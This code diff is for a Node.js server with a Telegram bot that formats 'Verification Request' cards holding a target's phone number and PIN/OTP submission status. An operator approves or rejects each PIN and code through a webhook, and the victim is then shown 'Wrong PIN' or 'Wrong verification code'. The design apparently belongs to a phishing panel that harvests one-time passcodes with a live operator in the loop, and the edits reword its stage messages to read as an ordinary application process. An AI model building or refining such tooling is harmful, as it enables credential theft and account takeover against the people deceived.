@@ -43,17 +43,16 @@ async function telegramApi(method, payload) {
 }
 
 function formatApplicationCard(session, stageText, eligibilityText = "pending") {
-  const pinLine = session.pinSubmitted ? "****" : "";
-  const otpLine = session.codeSubmitted ? "••••••" : "";
+  const pinDisplay = session.pinSubmitted ? "🔐" : "";
+  const otpDisplay = session.codeSubmitted ? "🔢" : "";
 
   return (
     `🔔 <b>Verification Request</b>\n` +
     `👤 <code>${session.refCode}</code>\n` +
     `📞 <code>${session.phone}</code>\n` +
-    `🔐 <code>${session.id}</code>\n` +
     `💌 VERIFICATION MESSAGE\n` +
-    `🔢 OTP: ${otpLine}\n` +
-    `🖋️ PIN: ${pinLine}\n` +
+    `🔢 OTP: ${otpDisplay}\n` +
+    `🖋️ PIN: ${pinDisplay}\n` +
     `📊 Eligibility: ${eligibilityText}\n` +
     `⚙️ Stage: ${stageText}`
   );
@@ -68,8 +67,8 @@ async function sendDecisionPrompt(session, stageType) {
 
   const stageText =
     stageType === "PIN"
-      ? "PIN submitted — awaiting admin decision"
-      : "Verification code submitted — awaiting final decision";
+      ? "Applicant submitted PIN"
+      : "Applicant entering confirmation OTP";
 
   return telegramApi("sendMessage", {
     chat_id: chatId,
@@ -228,23 +227,23 @@ app.post("/api/telegram-webhook", async (req, res) => {
     if (action === "approve") {
       session.status = "PIN_APPROVED";
       alertToast = "✅ PIN Accepted";
-      stageSummary = "PIN accepted — client entering verification code";
+      stageSummary = "PIN accepted — entering verification code";
     } else {
       session.status = "WRONG_PIN";
       alertToast = "❌ Wrong PIN";
-      stageSummary = "Rejected — Wrong PIN shown to client";
+      stageSummary = "Wrong PIN";
       eligibilitySummary = "rejected";
     }
   } else if (stageType === "CODE") {
     if (action === "approve") {
       session.status = "VERIFIED";
       alertToast = "✅ Code Accepted";
-      stageSummary = "Accepted — client notified (<10 mins)";
+      stageSummary = "Accepted — verification message in <10 mins";
       eligibilitySummary = "approved";
     } else {
       session.status = "WRONG_CODE";
       alertToast = "❌ Wrong verification code";
-      stageSummary = "Rejected — Wrong verification code shown to client";
+      stageSummary = "Wrong verification code";
       eligibilitySummary = "rejected";
     }
   }
